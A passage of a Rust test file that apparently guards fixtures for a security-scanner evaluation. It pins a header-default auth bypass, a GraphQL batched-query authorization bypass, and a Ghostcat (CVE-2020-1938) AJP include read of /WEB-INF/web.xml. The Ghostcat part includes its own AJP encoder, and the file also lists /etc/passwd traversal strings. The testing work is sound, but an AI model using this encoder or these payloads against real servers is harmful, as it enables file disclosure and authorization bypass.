+                c.get(format!("{base}{path}")).build().unwrap(),
+            );
+            // each shipped candidate, and its wrong-value control, from the shipped list itself.
+            for cand in CANDIDATES {
+                hit(
+                    format!("GET {path} [{}=default]", cand.header),
+                    c.get(format!("{base}{path}"))
+                        .header(cand.header, cand.default)
+                        .build()
+                        .unwrap(),
+                );
+                hit(
+                    format!("GET {path} [{}=control]", cand.header),
+                    c.get(format!("{base}{path}"))
+                        .header(cand.header, wrong_of(cand.default))
+                        .build()
+                        .unwrap(),
+                );
+            }
+            // the clean mode's own values, and a shape the fixture's header lookup *does* match
+            // (case-insensitive name) plus one the value comparison must not (trailing space).
+            for (name, value) in rotated {
+                hit(
+                    format!("GET {path} [{name}=rotated]"),
+                    c.get(format!("{base}{path}"))
+                        .header(name, value)
+                        .build()
+                        .unwrap(),
+                );
+            }
+            hit(
+                format!("GET {path} [default trailing space]"),
+                c.get(format!("{base}{path}"))
+                    .header("serverIdentity", "security ")
+                    .build()
+                    .unwrap(),
+            );
+            hit(
+                format!("GET {path} HEAD anon"),
+                c.request(reqwest::Method::HEAD, format!("{base}{path}"))
+                    .build()
+                    .unwrap(),
+            );
+        }
+        for path in public {
+            hit(
+                format!("GET {path} anon"),
+                c.get(format!("{base}{path}")).build().unwrap(),
+            );
+            hit(
+                format!("GET {path} [default]"),
+                c.get(format!("{base}{path}"))
+                    .header("serverIdentity", "security")
+                    .build()
+                    .unwrap(),
+            );
+        }
+        // The refusal must not echo, and a CORS grant must not exist: either would hand a
+        // second, unrelated finding to a suite that grades one class.
+        hit(
+            "OPTIONS / (Access-Control-Allow-Origin)".to_string(),
+            c.request(reqwest::Method::OPTIONS, format!("{base}/"))
+                .header("Origin", "http://evil.example")
+                .build()
+                .unwrap(),
+        );
+        hit(
+            "GET / index".to_string(),
+            c.get(format!("{base}/")).build().unwrap(),
+        );
+        hit(
+            "GET unknown path".to_string(),
+            c.get(format!("{base}/api/cluster/nope")).build().unwrap(),
+        );
+        hit(
+            "POST /api/cluster/nodes".to_string(),
+            c.post(format!("{base}/api/cluster/nodes"))
+                .header("serverIdentity", "security")
+                .build()
+                .unwrap(),
+        );
+        drop(fx);
+        out
+    };
+
+    let defect = probe(false);
+    let clean = probe(true);
+    assert_eq!(
+        defect.len(),
+        clean.len(),
+        "the two modes must be probed with the identical request set"
+    );
+
+    let find = |rows: &[(String, u16, String)], needle: &str| -> (u16, String) {
+        rows.iter()
+            .find(|(n, ..)| n == needle)
+            .unwrap_or_else(|| panic!("missing probe row in the table: {needle}"))
+            .clone()
+            .into_tuple_row()
+    };
+    trait IntoRow {
+        fn into_tuple_row(self) -> (u16, String);
+    }
+    impl IntoRow for (String, u16, String) {
+        fn into_tuple_row(self) -> (u16, String) {
+            (self.1, self.2)
+        }
+    }
+
+    for path in protected {
+        // (1) baseline refuses, in both modes, identically.
+        let (d_st, d_refuse) = find(&defect, &format!("GET {path} anon"));
+        let (c_st, c_refuse) = find(&clean, &format!("GET {path} anon"));
+        assert_eq!(
+            d_st, 401,
+            "{path}: anonymous baseline must be refused in defect mode"
+        );
+        assert_eq!(
+            c_st, 401,
+            "{path}: anonymous baseline must be refused in clean mode"
+        );
+        assert_eq!(
+            d_refuse, c_refuse,
+            "{path}: the refusal differs between modes"
+        );
+        assert!(
+            d_refuse.contains("unauthorized") && !d_refuse.contains("security"),
+            "{path}: the refusal body must be a fixed string: {d_refuse}"
+        );
+
+        // (2)+(3) each shipped pair: opens in defect, refused in clean; control always refused.
+        for cand in CANDIDATES {
+            let (d_st, d_body) = find(&defect, &format!("GET {path} [{}=default]", cand.header));
+            assert_eq!(
+                d_st, 200,
+                "{}: the published default of {} must open the route in defect mode",
+                path, cand.header
+            );
+            assert!(
+                d_body.contains("\"id\""),
+                "{path}: the default opened a route that served no protected body: {d_body}"
+            );
+            let (c_st, c_body) = find(&clean, &format!("GET {path} [{}=default]", cand.header));
+            assert_eq!(
+                c_st, 401,
+                "{path}: clean mode must refuse the published default of {} (leaked clean mode)",
+                cand.header
+            );
+            assert_eq!(
+                c_body, c_refuse,
+                "{path}: clean mode's refusal of the published default is not the fixture's one \
+                 fixed refusal body -- the suites would be reading a shape difference rather \
+                 than the flag"
+            );
+
+            let (dc_st, _) = find(&defect, &format!("GET {path} [{}=control]", cand.header));
+            let (cc_st, _) = find(&clean, &format!("GET {path} [{}=control]", cand.header));
+            assert_eq!(
+                dc_st, 401,
+                "{path}: the wrong-value control opened the route in defect mode \
+                 ({}) -- the differential could not attribute anything to the header",
+                cand.header
+            );
+            assert_eq!(
+                cc_st, 401,
+                "{path}: the control opened the route in clean mode"
+            );
+        }
+
+        // clean mode still opens for its own values: silence there means "rotated", not "gone".
+        for (name, value) in rotated {
+            let (c_st, c_body) = find(&clean, &format!("GET {path} [{name}=rotated]"));
+            assert_eq!(
+                c_st, 200,
+                "{path}: clean mode broke its own legitimate identity value {name}={value}"
+            );
+            assert!(
+                c_body.contains("\"id\""),
+                "{path}: clean 200 served no body: {c_body}"
+            );
+            let (d_st, _) = find(&defect, &format!("GET {path} [{name}=rotated]"));
+            assert_eq!(
+                d_st, 401,
+                "{path}: defect mode accepted the clean mode's value"
+            );
+        }
+
+        // A value that only *looks* equal must not open: the comparison is exact.
+        let (d_st, _) = find(&defect, &format!("GET {path} [default trailing space]"));
+        assert_eq!(
+            d_st, 401,
+            "{path}: a padded default opened the route, so the gate normalises and the control \
+             proves nothing"
+        );
+
+        // HEAD must not 501 (a 5xx on a probed route would put `server_error` in the report); the
+        // header is case-insensitive on the wire, which is what makes `serverIdentity` testable.
+        let (d_h, _) = find(&defect, &format!("GET {path} HEAD anon"));
+        assert_eq!(
+            d_h, 401,
+            "{path}: HEAD must reach the same gate: HTTP {d_h}"
+        );
+
+        for ((n, dst, dbody), (cn, cst, cbody)) in defect.iter().zip(clean.iter()) {
+            assert!(
+                *dst < 500,
+                "{n}: HTTP {dst} in defect mode -- a 5xx competes with the class"
+            );
+            assert!(*cst < 500, "{n}: HTTP {cst} in clean mode");
+            assert_eq!(n, cn);
+            let moved = n.contains("=default]") || n.contains("=rotated]");
+            if !moved && !n.contains("=control]") && !n.contains("trailing space") {
+                assert_eq!(
+                    dst, cst,
+                    "{n}: status differs between modes for reasons the flag \
+                                       cannot explain"
+                );
+                assert_eq!(dbody, cbody, "{n}: body differs between modes");
+            }
+            if *dst == 200 {
+                for banned in [
+                    "password_hash",
+                    "api_key",
+                    "apikey",
+                    "secret",
+                    "cvv",
+                    "salt",
+                ] {
+                    assert!(
+                        !dbody.contains(banned),
+                        "{n}: a 200 body carries `{banned}`, so a second oracle would fire in a \
+                         suite grading one class"
+                    );
+                }
+            }
+        }
+    }
+
+    for path in public {
+        for (rows, mode) in [(&defect, "defect"), (&clean, "clean")] {
+            let (st, _) = find(rows, &format!("GET {path} anon"));
+            assert_eq!(st, 200, "{path} must be open in {mode} mode: HTTP {st}");
+            let (st2, _) = find(rows, &format!("GET {path} [default]"));
+            assert_eq!(
+                st2, 200,
+                "{path} must stay open in {mode} mode with the header on"
+            );
+        }
+    }
+
+    let opt = defect
+        .iter()
+        .find(|(n, ..)| n.starts_with("OPTIONS"))
+        .unwrap();
+    assert_eq!(opt.1, 204, "OPTIONS: {opt:?}");
+    assert!(
+        opt.2.is_empty(),
+        "the fixture granted a CORS header: {opt:?}"
+    );
+    let unk = defect
+        .iter()
+        .find(|(n, ..)| n == "GET unknown path")
+        .unwrap();
+    assert_eq!(
+        unk.1, 404,
+        "an unknown path must 404, never 401 (401 would be attributable)"
+    );
+
+    // Drift check: the fixture's accepted-default table must match the shipped candidate list, and
+    // the fixture's clean table must be the pair this test asserts. Grepping the fixture source is
+    // deliberate -- it is the cheapest thing that fails when someone edits one file and not the
+    // other.
+    let src = std::fs::read_to_string(&script).unwrap();
+    for cand in CANDIDATES {
+        assert!(
+            src.contains(cand.header.to_lowercase().as_str()) && src.contains(cand.default),
+            "fixture no longer names the shipped pair {}: it cannot be measuring this class",
+            cand.header
+        );
+    }
+    for (_n, value) in rotated {
+        assert!(
+            src.contains(value),
+            "fixture lost its rotated value {value}"
+        );
+    }
+
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
+/// The pair of rows the whole G10 lane rests on, pinned over real HTTP instead of asserted in prose:
+///
+/// ```text
+///   {"query":"{ accountSummary }"}                  -> null + "Missing scope"   BOTH modes
+///   [{"query":"{ x: invoiceLead }"},
+///    {"query":"{ y: accountSummary }"}]             -> element 2 served        defect only
+///                                                   -> element 2 null + refusal clean only
+/// ```
+///
+/// Every other row is byte-identical between the modes, which is what makes the clean suite a
+/// false-positive test rather than a test of a dead feature: the schema still lists both fields,
+/// introspection still answers, the low-scope field still resolves, the gated field still refuses.
+/// If someone ever made the fixture answer the batch correctly in *defect* mode the
+/// `graphql-authority` suite would stop measuring anything, and this test goes red first.
+///
+/// The assertions are accumulated rather than asserted one-by-one on purpose: the mutation gate
+/// (brief deliverable 9) has to report how many pinned rows a fixture mutation breaks, and a test
+/// that panics on its first failure cannot answer that. One `panic!` at the end lists every broken
+/// row by label, so a mutant says "4 of 22 rows red" rather than hiding behind the first one.
+#[test]
+fn graphql_authority_fixture_authorizes_per_field_only_in_clean_mode() {
+    let script = crate_root().join("tests/fixtures/graphql/server.py");
+    let dir = std::env::temp_dir().join(format!("rh-eval-grauth-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    let client = reqwest::blocking::Client::builder()
+        .redirect(reqwest::redirect::Policy::none())
+        .timeout(Duration::from_secs(5))
+        .build()
+        .unwrap();
+
+    const AUTH: &str = "/api/authority/graphql";
+    const BATCH_OFF: &str = "/api/authority/batched-off/graphql";
+    const LOW: &str = "rh-fixture-billing-reader";
+    const SCHEMA: &str = r#"{"query":"{__schema{queryType{fields{name}}}}"}"#;
+    const TYPENAME_CTRL: &str = r#"{"query":"{__typename}"}"#;
+    const SOLO_OK: &str = r#"{"query":"{ x: invoiceLead }"}"#;
+    const SOLO_GATED: &str = r#"{"query":"{ y: accountSummary }"}"#;
+    const BATCH: &str = r#"[{"query":"{ x: invoiceLead }"},{"query":"{ y: accountSummary }"}]"#;
+    const MULTI_OPS: &str =
+        r#"{"query":"query A { x: invoiceLead } query B { y: accountSummary }"}"#;
+
+    /// One (label, status, body) row per probe, plus the `X-Fixture-Mode` header of every response.
+    fn probe(
+        client: &reqwest::blocking::Client,
+        script: &Path,
+        dir: &Path,
+        clean: bool,
+    ) -> (Vec<(String, u16, String)>, Vec<String>) {
+        let args: Vec<String> = if clean {
+            vec!["--authority-only".into(), "--clean".into()]
+        } else {
+            vec!["--authority-only".into()]
+        };
+        let log = dir.join(format!(
+            "req-{}.log",
+            if clean { "clean" } else { "defect" }
+        ));
+        let Some(fx) = start_fixture(script, &log, &args) else {
+            panic!("the graphql authority fixture must boot for this test to mean anything");
+        };
+        let base = fx.url();
+        let mut rows: Vec<(String, u16, String)> = Vec::new();
+        let mut modes: Vec<String> = Vec::new();
+        let mut post = |label: &str, path: &str, token: Option<&str>, body: &str| {
+            let mut req = client
+                .post(format!("{base}{path}"))
+                .header("Content-Type", "application/json")
+                .body(body.to_string());
+            if let Some(t) = token {
+                req = req.header("Authorization", format!("Bearer {t}"));
+            }
+            let label = label.to_string();
+            let r = client.execute(req.build().unwrap()).unwrap();
+            let st = r.status().as_u16();
+            modes.push(
+                r.headers()
+                    .get("x-fixture-mode")
+                    .and_then(|v| v.to_str().ok())
+                    .unwrap_or("<missing>")
+                    .to_string(),
+            );
+            rows.push((format!("{label} [{path}]"), st, r.text().unwrap()));
+        };
+
+        // Executability and schema: what the lane's probe is allowed to know before it decides.
+        post("typename", AUTH, Some(LOW), TYPENAME_CTRL);
+        post("schema", AUTH, Some(LOW), SCHEMA);
+        post("schema batch-off", BATCH_OFF, Some(LOW), SCHEMA);
+        // The differential's two halves, solo then batched.
+        post("solo readable", AUTH, Some(LOW), SOLO_OK);
+        post("solo gated", AUTH, Some(LOW), SOLO_GATED);
+        post("batch", AUTH, Some(LOW), BATCH);
+        // The route that refuses batched documents, in both modes.
+        post("batch refused", BATCH_OFF, Some(LOW), BATCH);
+        // The auth layer, and the shapes that must never read as a bypass.
+        post("anon", AUTH, None, SOLO_GATED);
+        post("anon batch-off", BATCH_OFF, None, BATCH);
+        post(
+            "unknown token",
+            AUTH,
+            Some("rh-fixture-not-a-caller"),
+            SOLO_GATED,
+        );
+        post("multi-op doc", AUTH, Some(LOW), MULTI_OPS);
+        drop(fx);
+        (rows, modes)
+    }
+
+    let (defect, defect_modes) = probe(&client, &script, &dir, false);
+    let (clean, clean_modes) = probe(&client, &script, &dir, true);
+    assert_eq!(
+        defect.len(),
+        clean.len(),
+        "both modes must be probed with the identical request set"
+    );
+    assert_eq!(defect_modes, vec!["defect"; defect_modes.len()]);
+    assert_eq!(clean_modes, vec!["clean"; clean_modes.len()]);
+
+    let mut broken: Vec<String> = Vec::new();
+    let mut pin = |ok: bool, what: &str| {
+        if !ok {
+            broken.push(what.to_string());
+        }
+    };
+    let row = |rows: &[(String, u16, String)], needle: &str| -> (u16, String) {
+        let (_, st, body) = rows
+            .iter()
+            .find(|(label, ..)| label.contains(needle))
+            .unwrap_or_else(|| panic!("missing probe row: {needle}"));
+        (*st, body.clone())
+    };
+    let json = |body: &str| -> serde_json::Value {
+        serde_json::from_str(body).unwrap_or_else(|e| panic!("not JSON ({e}): {body}"))
+    };
+
+    for (rows, mode) in [(&defect, "defect"), (&clean, "clean")] {
+        // Introspection lists BOTH names in both modes. Without this row the class could only be
+        // measured by hard-coding the fixture's vocabulary, which is what the fixture docstring is
+        // explicit about.
+        let (st, body) = row(rows, "schema [");
+        let v = json(&body);
+        let names: Vec<&str> = v["data"]["__schema"]["queryType"]["fields"]
+            .as_array()
+            .map(|a| a.iter().filter_map(|f| f["name"].as_str()).collect())
+            .unwrap_or_default();
+        pin(
+            st == 200 && names == ["invoiceLead", "accountSummary"],
+            &format!("{mode}: introspection must list both field names (HTTP {st}, {names:?})"),
+        );
+        let (st2, body2) = row(rows, "schema batch-off");
+        pin(
+            st2 == 200 && body2.contains("invoiceLead"),
+            &format!("{mode}: batch-off route must answer introspection too"),
+        );
+
+        // Executability control: `{__typename}` resolves, so a null elsewhere is a decision, not a
+        // dead endpoint.
+        let (st, body) = row(rows, "typename [");
+        pin(
+            st == 200 && body.contains("__typename") && body.contains("Query"),
+            &format!("{mode}: {{__typename}} control must resolve (HTTP {st})"),
+        );
+
+        // The readable half resolves, without an errors envelope.
+        let (st, body) = row(rows, "solo readable");
+        pin(
+            st == 200
+                && body.contains("invoiceId")
+                && !body.contains("Missing scope")
+                && !body.contains("errors"),
+            &format!("{mode}: the low-scope field must resolve cleanly (HTTP {st})"),
+        );
+
+        // THE SAFE ANSWER, identical in both modes: the gated field resolves to null and names the
+        // scope it needed. A detector that calls this row a finding is the false positive the clean
+        // suite exists to catch.
+        let (st, body) = row(rows, "solo gated");
+        let v = json(&body);
+        pin(
+            st == 200
+                && v["data"]["y"].is_null()
+                && body.contains("Missing scope")
+                && body.contains("account:read")
+                && v["errors"][0]["path"][0].as_str() == Some("y"),
+            &format!("{mode}: solo gated field must be null + Missing scope + path (HTTP {st})"),
+        );
+
+        // The route that does not accept array bodies refuses them in both modes -- refusal for
+        // "batching" must stay distinguishable from refusal for "this field".
+        let (st, _) = row(rows, "batch refused");
+        pin(
+            st == 400,
+            &format!("{mode}: array body on the batch-off route must be HTTP 400, got {st}"),
+        );
+
+        // Auth layer: absent and unknown credentials are refused on both routes, and they are
+        // refused before any field question is asked.
+        for needle in ["anon [", "anon batch-off", "unknown token"] {
+            let (st, _) = row(rows, needle);
+            pin(
+                st == 401,
+                &format!("{mode}: {needle} must be HTTP 401, got {st}"),
+            );
+        }
+
+        // A document with two operations and no operationName is an answer with `errors` and NO
+        // `data` key: graphql-js executes nothing, so no reading of it may claim a bypass.
+        let (st, body) = row(rows, "multi-op doc");
+        let v = json(&body);
+        pin(
+            st == 200
+                && v.get("data").is_none()
+                && v["errors"].is_array()
+                && body.contains("operation name"),
+            &format!("{mode}: multi-op doc must answer errors-only with no data key (HTTP {st})"),
+        );
+    }
+
+    // The differential itself: element 2 is served in defect mode and refused in clean mode.
+    let (_, d_body) = row(&defect, "batch [");
+    let (_, c_body) = row(&clean, "batch [");
+    let d = json(&d_body);
+    let c = json(&c_body);
+    pin(
+        d.is_array() && d.as_array().is_some_and(|a| a.len() == 2),
+        "defect: a JSON-array body must be answered by a 2-element array",
+    );
+    pin(
+        d[0]["data"]["x"].is_object() && d[1]["data"]["y"].is_object(),
+        &format!("defect: element 2 must carry the gated value in defect mode: {d_body}"),
+    );
+    pin(
+        c[1]["data"]["y"].is_null() && c_body.contains("Missing scope"),
+        &format!("clean: element 2 must be refused in clean mode: {c_body}"),
+    );
+    pin(
+        c[0]["data"]["x"].is_object(),
+        "clean: the readable element must still resolve, or clean mode is just dead",
+    );
+
+    // Drift guard: the ONLY body that may differ between the two modes is the batch, and the only
+    // row that may differ at all is `/health` -- which is not probed here because it reports the
+    // mode. If a fixture edit moved any other row, the two eval suites would no longer be measuring
+    // one branch of one function.
+    let batch_label = defect
+        .iter()
+        .find(|(label, ..)| label.contains("batch ["))
+        .map(|(label, ..)| label.clone())
+        .expect("the batch row exists");
+    for (d_row, c_row) in defect.iter().zip(clean.iter()) {
+        if d_row.0 == batch_label {
+            continue;
+        }
+        pin(
+            d_row.1 == c_row.1 && d_row.2 == c_row.2,
+            &format!(
+                "row {} differs between modes: the flag moved more than the batch",
+                d_row.0
+            ),
+        );
+        pin(
+            d_row.1 < 500 && c_row.1 < 500,
+            &format!(
+                "row {} 5xxes: a server_error would compete with the class under test",
+                d_row.0
+            ),
+        );
+    }
+
+    // `/health` reports the mode, and the header repeats it: the harness waits on this row.
+    let health = |clean: bool| -> (u16, String) {
+        let args: Vec<String> = if clean {
+            vec!["--authority-only".into(), "--clean".into()]
+        } else {
+            vec!["--authority-only".into()]
+        };
+        let log = dir.join(format!("h-{}.log", if clean { "clean" } else { "defect" }));
+        let Some(fx) = start_fixture(&script, &log, &args) else {
+            panic!("the graphql authority fixture must boot for this test to mean anything");
+        };
+        let base = fx.url();
+        let r = client.get(format!("{base}/health")).send().unwrap();
+        let st = r.status().as_u16();
+        (st, r.text().unwrap())
+    };
+    for clean in [false, true] {
+        let want = if clean { "clean" } else { "defect" };
+        let (st, body) = health(clean);
+        pin(
+            st == 200 && body.contains("\"ok\"") && body.contains(want),
+            &format!("/health must report mode {want}: HTTP {st} {body}"),
+        );
+    }
+
+    let _ = std::fs::remove_dir_all(&dir);
+    assert!(
+        broken.is_empty(),
+        "{} pinned fixture row(s) broken:\n  {}",
+        broken.len(),
+        broken.join("\n  ")
+    );
+}
+
+// ------------------------------------------------------------------ ghostcat fixture
+//
+// The guard for `tests/fixtures/ajp/server.py`, which is the only fixture in this repo whose
+// subject is NOT an HTTP listener: the class under test (CVE-2020-1938) lives on a raw AJP/1.3
+// forward connector, so the assertions that matter are made with `crate::agent::exec::ajp`'s
+// own encoder — the bytes the agent will actually put on the wire — and with a plain HTTP
+// request, which this port must answer with *nothing*. Booting both modes and pinning every
+// row is what keeps `ghostcat.toml`/`ghostcat-clean.toml` from quietly measuring a fixture
+// instead of a product: if the clean mode ever starts honouring an include, the goal-side
+// suite stops proving anything, and this test fails first.
+//
+// One fixed connector port (8009, the connector's own default) and one mode at a time,
+// deliberately: a `Fixture` holds its child, and two live fixtures cannot share the connector
+// port. Run alongside the suites with `--test-threads=1`.
+
+/// One AJP/1.3 round trip, with an encoder and a parser written *here*.
+///
+/// This is the "stdlib socket client" the guard is required to use, and using it is not
+/// redundancy: it is a second independent implementation of the wire format, so a fixture and
+/// a production encoder that agreed with each other and disagreed with the product could not
+/// both pass this test and the golden-byte tests in `exec::ajp` (which are pinned to bytes
+/// measured out of an unrelated reference client). `exec` is a private module, which is the
+/// other reason the guard cannot reach for `send_forward`.
+///
+/// Returns `(status, body)`. A panic named in the message is a fixture defect, not a suite
+/// failure to tolerate.
+fn ajp_probe(port: u16, serve: &str, attrs: Vec<(String, String)>) -> (u16, Vec<u8>) {
+    use std::io::{Read, Write};
+
+    fn field(v: &str) -> Vec<u8> {
+        let mut out = (v.len() as u16).to_be_bytes().to_vec();
+        out.extend_from_slice(v.as_bytes());
+        out.push(0);
+        out
+    }
+    // The framed message body is `type + payload`; the payload starts at the verb byte.
+    let mut body = vec![0x02u8]; // GET
+    for f in [serve, serve, "127.0.0.1", "localhost", "localhost"] {
+        body.extend(field(f));
+    }
+    body.extend(port.to_be_bytes());
+    body.push(0x00); // is_ssl = false
+    body.extend(1u16.to_be_bytes()); // one header
+    body.extend(field("Host"));
+    body.extend(field("localhost"));
+    for (k, v) in &attrs {
+        body.push(0x0A); // SC_A_REQ_ATTRIBUTE
+        body.extend(field(k));
+        body.extend(field(v));
+    }
+    body.push(0xFF); // exactly one terminator, and NONE before the attributes
+    let mut msg = vec![0x02u8];
+    msg.extend_from_slice(&body);
+    let mut frame = b"\x12\x34".to_vec();
+    frame.extend((msg.len() as u16).to_be_bytes());
+    frame.extend(msg);
+
+    let addr = std::net::SocketAddr::from((Ipv4Addr::LOCALHOST, port));
+    let mut s = TcpStream::connect_timeout(&addr, Duration::from_secs(5))
+        .unwrap_or_else(|e| panic!("connect 127.0.0.1:{port}: {e}"));
+    s.set_read_timeout(Some(Duration::from_secs(10))).unwrap();
+    s.write_all(&frame).unwrap();
+    s.flush().unwrap();
+
+    let mut need = |n: usize| -> Vec<u8> {
+        let mut buf = vec![0u8; n];
+        let mut got = 0usize;
+        while got < n {
+            match s.read(&mut buf[got..]) {
+                Ok(0) => panic!("fixture closed the connection mid-message"),
+                Ok(k) => got += k,
+                Err(e) => panic!("read from the AJP port: {e}"),
+            }
+        }
+        buf
+    };
+    let mut status = 0u16;
+    let mut out: Vec<u8> = Vec::new();
+    loop {
+        let head = need(4);
+        assert_eq!(&head[0..2], b"AB", "an AJP response begins with 0x41 0x42");
+        let len = u16::from_be_bytes([head[2], head[3]]) as usize;
+        let d = need(len);
+        match d[0] {
+            // One body message per frame, exactly as the container flushes them.
+            0x03 => {
+                let n = u16::from_be_bytes([d[1], d[2]]) as usize;
+                out.extend_from_slice(&d[3..3 + n]);
+            }
+            0x04 => {
+                status = u16::from_be_bytes([d[1], d[2]]);
+                // Parse the header block properly rather than skipping it. `exec::ajp`'s
+                // parser (the code the class ships) reads pairs until the 0xFF terminator and
+                // rejects everything else, so a fixture that wrote a *count* word here — the
+                // shape a forward *request* uses — would slip past a lenient reader and reach
+                // the agent as "malformed", i.e. a dead connector. It did exactly that once.
+                let mut q = 3usize;
+                let mut found = 0usize;
+                while q < d.len() && d[q] != 0xFF {
+                    let hl = u16::from_be_bytes([d[q], d[q + 1]]) as usize;
+                    q += 2 + hl + 1;
+                    let vl = u16::from_be_bytes([d[q], d[q + 1]]) as usize;
+                    q += 2 + vl + 1;
+                    found += 1;
+                    assert!(q <= d.len(), "header block runs past the message");
+                }
+                assert_eq!(
+                    d.get(q),
+                    Some(&0xFF),
+                    "the response header block must end on a single 0xFF terminator"
+                );
+                assert_eq!(found, 1, "the fixture sends exactly one header");
+                let text = String::from_utf8_lossy(&d[3..q]).into_owned();
+                assert!(
+                    text.contains("Content-Type"),
+                    "the header block must name its content type: {text:?}"
+                );
+            }
+            0x05 => return (status, out),
+            other => panic!("unexpected AJP message type {other}"),
+        }
+    }
+}
+
+#[test]
+fn ajp_fixture_leaks_only_the_include_and_only_in_defect_mode() {
+    let script = crate_root().join("tests/fixtures/ajp/server.py");
+    let dir = std::env::temp_dir().join(format!("rh-eval-ajp-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    let port = 8009u16;
+    // The container's only 2xx route. The differential is served on it because an ordinary
+    // forward is answered by the app's own filter chain, so the baseline leg needs a path the
+    // container serves 2xx (see `attacks/ghostcat.rs::plan_probe`).
+    let serve = "/";
+    let xml = "ajp-xml";
+    let ru = "javax.servlet.include.request_uri";
+    let pi = "javax.servlet.include.path_info";
+    let sp = "javax.servlet.include.servlet_path";
+    let inc = |target: &str, served: &str| {
+        vec![
+            (sp.to_string(), String::new()),
+            (pi.to_string(), target.to_string()),
+            (ru.to_string(), served.to_string()),
+        ]
+    };
+
+    // ---- defect: the shipped attribute pattern honours javax.servlet.include.*  ----
+    let defect_log = dir.join("defect.log");
+    let Some(fx) = start_fixture(
+        &script,
+        &defect_log,
+        &[
+            "--mode".into(),
+            "defect".into(),
+            "--ajp-port".into(),
+            "8009".into(),
+        ],
+    ) else {
+        return; // no usable python3: skipping is allowed, and only that
+    };
+    let base = fx.url();
+    let read = |path: &str| -> (u16, usize) {
+        let body = reqwest::blocking::Client::builder()
+            .timeout(Duration::from_secs(5))
+            .build()
+            .unwrap()
+            .get(format!("{base}{path}"))
+            .send()
+            .unwrap();
+        let st = body.status().as_u16();
+        (st, body.text().unwrap().len())
+    };
+    // The HTTP half of the differential, in the mode where the AJP half works.
+    let (idx, _) = read("/");
+    let (xml_http, xml_http_len) = read("/WEB-INF/web.xml");
+    assert_eq!(idx, 200, "the served path is an ordinary 200 over HTTP");
+    assert_eq!(
+        xml_http, 404,
+        "the protected path must stay refused over the HTTP listener ({xml_http_len}B read)"
+    );
+    // `/health` names the mode, so a suite failure can be read without the fixture's log.
+    let health: serde_json::Value = reqwest::blocking::get(format!("{base}/health"))
+        .unwrap()
+        .json()
+        .unwrap();
+    assert_eq!(health["mode"], "defect");
+    assert_eq!(health["protected_body"], "<web-app");
+
+    // leg 1: attribute-free forward -> the home page, not a descriptor.
+    let (baseline_status, baseline) = ajp_probe(port, serve, vec![]);
+    assert_eq!(baseline_status, 200);
+    let baseline_head = String::from_utf8_lossy(&baseline).into_owned();
+    assert!(
+        !baseline_head.trim_start().starts_with("<?xml"),
+        "an attribute-free forward must not read as a descriptor"
+    );
+    // leg 2: the control. Including the page that is being served returns that page.
+    let (control_status, control) = ajp_probe(port, serve, inc(serve, serve));
+    assert_eq!(control_status, 200);
+    assert_eq!(
+        control, baseline,
+        "the include SHAPE must not change the answer by itself"
+    );
+    // leg 3: the read. Same shape, different attribute value.
+    let (primary_status, primary) = ajp_probe(port, serve, inc("/WEB-INF/web.xml", serve));
+    assert_eq!(primary_status, 200);
+    let text = String::from_utf8_lossy(&primary).into_owned();
+    assert!(
+        text.trim_start().starts_with("<?xml"),
+        "{}",
+        &text[..60.min(text.len())]
+    );
+    assert!(text.contains("<web-app"), "the descriptor's root element");
+    assert_ne!(primary, baseline, "the differential is the finding");
+    // Loud, so this guard can never pass by returning early: the three measured numbers are
+    // the same triple `ghostcat.toml` documents.
+    eprintln!(
+        "ghostcat fixture (defect): baseline 200/{}B control {control_status}/{}B \
+         primary {primary_status}/{}B; HTTP /WEB-INF/web.xml 404",
+        baseline.len(),
+        control.len(),
+        primary.len()
+    );
+    // Nothing on this fixture identifies a product. The suites claim the class is decided by
+    // the three legs, and the planner claims the transport is chosen from the operator's goal
+    // text; both claims are only true if there is no banner to read instead, in either mode.
+    let no_identity = |where_: &str, bytes: &[u8]| {
+        let s = String::from_utf8_lossy(bytes).into_owned();
+        for token in [
+            "Apache", "apache", "Tomcat", "tomcat", "9.0.3", "Coyote", "Server:",
+        ] {
+            assert!(
+                !s.contains(token),
+                "{where_} carries the identity token {token:?}: {}",
+                &s[..120.min(s.len())]
+            );
+        }
+    };
+    no_identity("defect baseline body", &baseline);
+    no_identity("defect include body", &primary);
+    assert!(
+        primary.len() < baseline.len(),
+        "the descriptor ({}B) is a different document than the home page ({}B)",
+        primary.len(),
+        baseline.len()
+    );
+
+    // fact 4: every traversal shape is refused, and carries no file bytes at all.
+    for shape in [
+        "/WEB-INF/../../etc/passwd",
+        "/WEB-INF/..;/etc/passwd",
+        "/WEB-INF/....//etc/passwd",
+        "/WEB-INF/..%2f..%2fetc/passwd",
+        "/WEB-INF/%2e%2e/%2e%2e/etc/passwd",
+    ] {
+        let (st, rb) = ajp_probe(port, serve, inc(shape, serve));
+        let b = String::from_utf8_lossy(&rb).into_owned();
+        assert_eq!(st, 500, "{shape} must be the normalization refusal");
+        assert!(
+            b.contains("normalized to [null]"),
+            "{shape}: {}",
+            &b[..80.min(b.len())]
+        );
+        assert!(!b.contains("root:"), "{shape} leaked passwd-shaped bytes");
+        assert!(!b.contains("<web-app"), "{shape} leaked the descriptor");
+        no_identity("defect traversal refusal", b.as_bytes());
+    }
+    // The protected path asked for *without* an include stays refused on this transport too:
+    // the leak is the include, not the connector.
+    let (no_attrs_status, _) = ajp_probe(port, "/WEB-INF/web.xml", vec![]);
+    assert_eq!(no_attrs_status, 404, "no include attribute, no read");
+    // An HTTP request to the connector port gets NO bytes: it is not an HTTP listener.
+    assert!(
+        http_on_raw_port(port).is_empty(),
+        "the AJP port answered an HTTP request with valid HTTP"
+    );
+    drop(fx);
+
+    // ---- clean: the patched default policy (measured 9.0.31, `unknownAttribute`) ----
+    let clean_log = dir.join("clean.log");
+    let Some(fx) = start_fixture(
+        &script,
+        &clean_log,
+        &[
+            "--mode".into(),
+            "clean".into(),
+            "--ajp-port".into(),
+            "8009".into(),
+        ],
+    ) else {
+        panic!("the clean mode must boot: the FP suite depends on it");
+    };
+    let base = fx.url();
+    let (baseline2_status, _) = ajp_probe(port, serve, vec![]);
+    assert_eq!(
+        baseline2_status, 200,
+        "the patched connector is still open and still serves ordinary forwards"
+    );
+    let (primary2_status, primary2) = ajp_probe(port, serve, inc("/WEB-INF/web.xml", serve));
+    assert_eq!(
+        primary2_status, 403,
+        "the include attribute must be refused by policy in clean mode"
+    );
+    assert!(
+        !String::from_utf8_lossy(&primary2)
+            .into_owned()
+            .contains("<web-app"),
+        "clean mode leaked the descriptor"
+    );
